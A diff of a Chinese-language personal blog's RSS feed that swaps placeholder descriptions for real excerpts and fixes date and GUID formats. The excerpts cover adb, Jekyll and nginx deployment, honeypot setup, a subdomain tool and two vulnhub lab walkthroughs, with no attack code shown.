+        <description>adb简介 adb（Android Debug Bridge）Android调试桥是一种功能多样的命令行工具，可让设备之间（PC端和移动端）进行通信。 adb 命令便于执行各种设备操作（例如安装和调试应用），并提供对 Unix Shell（可用来在设备上运行各种命令）的访问权限。 它是一种客户端-服务器程序。 一、adb连接 本菜使用的是模拟器，不同模拟器端口不一样。比如谷歌模拟器端口则默认为5555; $ adb connect 127.0.0.1:21503 adb server is out of date. killing... * daemon started successful…</description>
+        <pubDate>Sat, 30 Nov 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/android-debug-brige/</link>
-        <guid isPermaLink="true">/blog/2019/android-debug-brige/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/android-debug-brige/</guid>
         
         <category>笔记</category>
         
@@ -2613,15 +2609,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 多子域：JEKYLL优雅地部署于NGINX</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/11/22
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文主要介绍服务端的Jekyll站点部署方法，以及相关的一揽子问题及解决方案； 于 2021年 6月27日 星期日 20时19分07秒 CST修改，个人建议 优雅地使用： 阐述Jekyll的工作问题； 解决多子域问题：nginx配置文件，使得nginx文件配置更加容易移植、运维…. 解决Web代码更新问题：Git X B4xinSynchronize 使用nginx作为jekyll博客的服务启动容器介绍： 零：Jekyll如何工作 首先先从用户角度解释一下我理解中的jekyll服务的运行原理 1.编写markdown文档 -&amp;gt; 2.markdown解析 -&amp;gt; 3.jekyll运行…</description>
+        <pubDate>Fri, 22 Nov 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/nginx-with-jekyll-site/</link>
-        <guid isPermaLink="true">/blog/2019/nginx-with-jekyll-site/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/nginx-with-jekyll-site/</guid>
         
         <category>Web</category>
         
@@ -2632,15 +2628,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: Docker环境下T-pot蜜罐部署记录</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/11/21
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>摘要:最近在网上冲浪看到一个开源蜜罐项目，看到是基于web的蜜罐项目，web页面是真好看。突发奇想正好手头有个公网ip，最近也在为论文数据来源发愁，索性来试试看。 先说结论，安装失败。本篇持续更新～（滑稽） 看介绍项目的帖子说，最新版T-pot 18是基于ubuntu server 18.04 TLS进行部署。果断使用docker试试～ 1.docker安装使用 1.1使用apt-get进行安装 安装必要的一些系统工具 sudo apt-get update sudo apt-get -y install apt-transport-https ca-certificates curl so…</description>
+        <pubDate>Thu, 21 Nov 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/dokcer-t-pot/</link>
-        <guid isPermaLink="true">/blog/2019/dokcer-t-pot/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/dokcer-t-pot/</guid>
         
         <category>安全工具</category>
         
@@ -2651,15 +2647,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「笔记」：Jekyll for linux.服务器部署历程</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/11/18
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>申明：背景图来自微博@胡歌，侵删～不过胡歌这么可爱应该不会介意的 第一个问题：这玩意儿是什么？通俗的来讲： Jekyll = web server + static blog + front end UI 如果你想拥有一个自己的博客但是苦于数据库没学好，你可以来试试看；再如果想学前端，你也可以试试看～ 做配置前请默念三遍四者之间的关系，保证倒背如流在进行下一步： 1.Ruby 是语言。 2.gem 是一组 Ruby 程序，类似于「包」的概念。 3.RubyGems 是 Ruby 的包管理器，用来管理和安装 gems 的。 4.bundle是用来管理gems的项目，确保能够正确地安装项目依赖，…</description>
+        <pubDate>Mon, 18 Nov 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/jekyll-in-linux/</link>
-        <guid isPermaLink="true">/blog/2019/jekyll-in-linux/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/jekyll-in-linux/</guid>
         
         <category>笔记</category>
         
@@ -2670,15 +2666,15 @@
         
       </item>
     
+      
       <item>
         <title>top: 「起源」：我与ERRORS</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/09/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>摘要：想自己做个人博客已经不是一天两天了。正好，最近闲了下来，趁着年前有时间，来把这个事情了结掉。（文尾有彩蛋～） 我以初中物理的思路简单构思了一下这个站，简称三个W：What+Why+How WHAT？是什么 我其实也一直在纠结，搭建一个这样的博客的意义何在，难道是这样一个刀枪不入的却又孤独的独角戏吗？显然不是，因为这并不是一个没有温度的博客，每篇文章内都倾注了我的心血；同时在我对这些过程进行复现、记录时，对于shell command的掌握、理解又进一步加深。所以并不说得上没有意义，我觉得反之，意义非凡；或者等我老了，或许足够幸运，这个站还在，我跟我的孩子们吹牛，我也曾经年轻过、努力过啊…</description>
+        <pubDate>Wed, 11 Sep 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/top/2019/first-day/</link>
-        <guid isPermaLink="true">/top/2019/first-day/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/top/2019/first-day/</guid>
         
         <category>笔记</category>
         
@@ -2689,15 +2685,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「移植」Ubuntu With Arm公网存储容器搭建记录</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/09/1
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>声明：本文章首发于华为云鲲鹏社区，同步于作者个人博客:) 鲲鹏云服务器Ubuntu 18.04 64bit with ARM PHP+NGINX软链接演示 摘要：华为云社区的活动好多～最近领了个ARM云服务器。打算用服务器搭建一个云存储服务容器方便自己上传论文，说干就干，于是就是在网上找了个开源的项目。下载压缩包下来完事，发现没有php环境，得自己配置。行吧，自己配。 1.安装nginx网站服务器 1.1 换源 安装web前记得先把源换一下，ubuntu的官方源我也测试了，确实有点慢。注意换源要换成ARM的版本。这个本菜换的源供大家参考。 # vi /etc/apt/sources.list…</description>
+        <pubDate>Sun, 01 Sep 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/Ubuntu-linux-with-arm/</link>
-        <guid isPermaLink="true">/blog/2019/Ubuntu-linux-with-arm/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/Ubuntu-linux-with-arm/</guid>
         
         <category>软件移植</category>
         
@@ -2710,15 +2706,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「FINDOMAIN」：跨平台子域名搜集工具</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/09/1
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>摘要:之前在暑假里申请注册了个云先知平台账号，平时没事闲（mo）着（yang）的（gong）时候当当土拨鼠挖挖洞。挖过的都懂，是一个类似于渗透测试的中心化平台。乙方公司有这个需求，通过这个平台发放任务，通过不同的漏洞等级【严重】-【高危】-【中危】-【低危】，严重就是危及到服务器权限，能够get web shell、root甚至横向渗透，依次类推每一项，危及程度依次类推，有兴趣的朋友自行搜索体会（你们可以猜猜xss在哪个位置）。 以上背景，每份任务都会规定好一些任务域名，指定好。其他的域名没有备案不允许碰。如： 重点就来了，前面的*,是需要我们自己去测试的，也就是说，不同的 * 会有别样的惊…</description>
+        <pubDate>Sun, 01 Sep 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/findomain/</link>
-        <guid isPermaLink="true">/blog/2019/findomain/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/findomain/</guid>
         
         <category>安全工具</category>
         
@@ -2729,15 +2725,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「渗透」SVG的神秘力量：minUv2</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/09/1
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>categories: blog Web 漏洞复现 渗透 vulnhub 序言 hello,各位。最近闲来无事，工作之余偷偷用公司电脑测试入侵了一个linux靶机，遂记录下。（手动狗头） 这个靶机本身难度适中，复现了svg的代码执行漏洞且要求对linux的系统命令较为熟悉；svg大体来说是一种图像文件格式，基于XML，由W3C联盟进行开发的，支持网页打开，编辑方便等。可以自行深入搜索~各位大佬见笑。 一、靶机简介 minUv2下载地址: Download (Mirror) Download (Torrent) 二、实战 江湖规矩，神器开路：首先先用Nmap扫描确定靶机地址。发现靶机ip。 这…</description>
+        <pubDate>Sun, 01 Sep 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/minUv2-walkthrough/</link>
-        <guid isPermaLink="true">/blog/2019/minUv2-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/minUv2-walkthrough/</guid>
         
         <category>Web</category>
         
@@ -2752,15 +2748,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「渗透」:PumpkinRaising-密码学的奥义</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/07/15
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>序言 hello,各位看官。最近忙里偷闲花了两天时间测试入侵了一个linux靶机，遂记录下。这个靶机我觉得挺适合刚入门的有一些基础的白帽子，对就是你！，大部分flag都是利用一些工具来获得。大佬看客笑看便是（手动狗头）。 整篇记录的都是小弟的思路，看官们跟着小弟的思路看就是了，会有些乱。见笑。 一、靶机 靶机来自vulnhub，下载地址如下： PumpkinRaising: Download (Mirror): https://download.vulnhub.com/missionpumpkin/PumpkinRaising.ova Download (Torrent): https://…</description>
+        <pubDate>Mon, 15 Jul 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/PumpkinRaising-walkthrough/</link>
-        <guid isPermaLink="true">/blog/2019/PumpkinRaising-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/PumpkinRaising-walkthrough/</guid>
         
         <category>Web</category>
         
